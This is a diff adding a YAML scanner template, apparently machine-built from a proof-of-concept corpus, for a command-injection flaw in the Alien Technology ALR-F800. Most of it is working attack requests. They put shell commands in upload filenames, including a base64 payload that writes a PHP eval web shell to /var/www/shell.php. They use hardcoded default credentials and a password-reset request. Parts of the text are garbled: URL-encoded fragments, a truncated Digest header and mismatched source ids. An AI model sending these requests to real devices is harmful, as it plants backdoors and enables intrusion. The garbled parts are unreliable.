@@ -1,0 +1,162 @@
+Id:
+VulnIde: 'vuln-Tss-6880'
+Name: 'Alien Technology路由ALR-F800存在命令执行漏洞-331'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/cgi-bin/upgrade.cgi'
+    Headers: |-
+      Authorization: Basic YWxpZW46cGFzc3dvcmQ=
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+    PostData: |-
+      ------WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+      Content-Disposition: form-data; name="uploadedFile"; filename=";echo ZWNobyAiPD9waHAgZXZhbChcJF9SRVFVRVNUWydjbWQnXSk7Pz4iID4gL3Zhci93d3cvc2hlbGwucGhw| base64 -d | sh"
+      Content-Type: application/octet-stream
+      Hi！
+      ------WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+      命令执行
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/admin/system.html'
+    Headers: |-
+      Authorization: Digest username="alien", realm="Authorized users only", nonce="e01f9b86814aced6260f94fdfc978b21", uri="/admin/system.html", response="cbc415aecfcceb4a4afa23973960b8da", qop=auth, nc=000000cc, cnonce="dd03b48ea65cac94" #REPLACE THIS
+    PostData: |-
+      ------WebKitFormBoundaryJpks6wYXiOago8MS
+      Content-Disposition: form-data; name="upload_max_filesize"
+      3M
+      ------WebKitFormBoundaryJpks6wYXiOago8MS
+      Content-Disposition: form-data; name="uploadedFile"; filename=";whoami"
+      Content-Type: application/octet-stream
+      123
+      ------WebKitFormBoundaryJpks6wYXiOago8MS
+      Content-Disposition: form-data; name="action"
+      Install
+      ------WebKitFormBoundaryJpks6wYXiOago8MS--%3C/pre%3E
+      # ALR-F800存在命令执行漏洞
+      漏洞类型: RCE
+      涉及版本: 未知
+      利用路径: /cmd.php
+      /cgi-bin/upgrade.cgi
+      /admin/system.html
+      详情
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Alien Technology路由ALR-F800存在命令执行漏洞-331
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EALR-F800存在命令执行漏洞%3C/h1%3E%3Cp%3E漏洞类型: RCE%3Cbr/%3E涉及版本: 未知%3Cbr/%3E利用路径: /cmd.php%3Cbr/%3E/cgi-bin/upgrade.cgi%3Cbr/%3E/admin/system.html%3Cbr/%3E详情%3C/p%3E%3Cpre class="brush:bash;toolbar:false"%3EPOST /cmd.php HTTP/1.1
+  Host: 
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 21
+  cmd=help
+  重置密码
+  POST /cmd.php HTTP/1.1
+  Host: VULNERABLE_SERVER_IP
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 21
+  cmd=password=password
+  写文件
+  POST /cgi-bin/upgrade.cgi HTTP/1.1
+  Host: VULNERABLE_SERVER_IP
+  Authorization: Basic YWxpZW46cGFzc3dvcmQ=
+  Content-Length: 301
+  Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+  ------WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+  Content-Disposition: form-data; name="uploadedFile"; filename=";echo ZWNobyAiPD9waHAgZXZhbChcJF9SRVFVRVNUWydjbWQnXSk7Pz4iID4gL3Zhci93d3cvc2hlbGwucGhw| base64 -d | sh"
+  Content-Type: application/octet-stream
+  Hi！
+  ------WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+  命令执行
+  POST /admin/system.html HTTP/1.1
+  Host: VULNERABLE_SERVER_IP
+  Content-Length: 412
+  Cache-Control: max-age=0
+  Authorization: Digest username="alien", realm="Authorized users only", nonce="e01f9b86814aced6260f94fdfc
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-16687）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116687
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Alien Technology路由ALR-F800存在命令执行漏洞-331
+    Description: |
+      【语料描述】Alien Technology路由ALR-F800存在命令执行漏洞-331
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EALR-F800存在命令执行漏洞%3C/h1%3E%3Cp%3E漏洞类型: RCE%3Cbr/%3E涉及版本: 未知%3Cbr/%3E利用路径: /cmd.php%3Cbr/%3E/cgi-bin/upgrade.cgi%3Cbr/%3E/admin/system.html%3Cbr/%3E详情%3C/p%3E%3Cpre class="brush:bash;toolbar:false"%3EPOST /cmd.php HTTP/1.1
+      Host: 
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 21
+      cmd=help
+      重置密码
+      POST /cmd.php HTTP/1.1
+      Host: VULNERABLE_SERVER_IP
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 21
+      cmd=password=password
+      写文件
+      POST /cgi-bin/upgrade.cgi HTTP/1.1
+      Host: VULNERABLE_SERVER_IP
+      Authorization: Basic YWxpZW46cGFzc3dvcmQ=
+      Content-Length: 301
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+      ------WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+      Content-Disposition: form-data; name="uploadedFile"; filename=";echo ZWNobyAiPD9waHAgZXZhbChcJF9SRVFVRVNUWydjbWQnXSk7Pz4iID4gL3Zhci93d3cvc2hlbGwucGhw| base64 -d | sh"
+      Content-Type: application/octet-stream
+      Hi！
+      ------WebKitFormBoundaryQ3keNKAe5AQ9G7bs
+      命令执行
+      POST /admin/system.html HTTP/1.1
+      Host: VULNERABLE_SERVER_IP
+      Content-Length: 412
+      Cache-Control: max-age=0
+      Authorization: Digest username="alien", realm="Authorized users only", nonce="e01f9b86814aced6260f94fdfc
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-16687）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-16687)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-16687). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
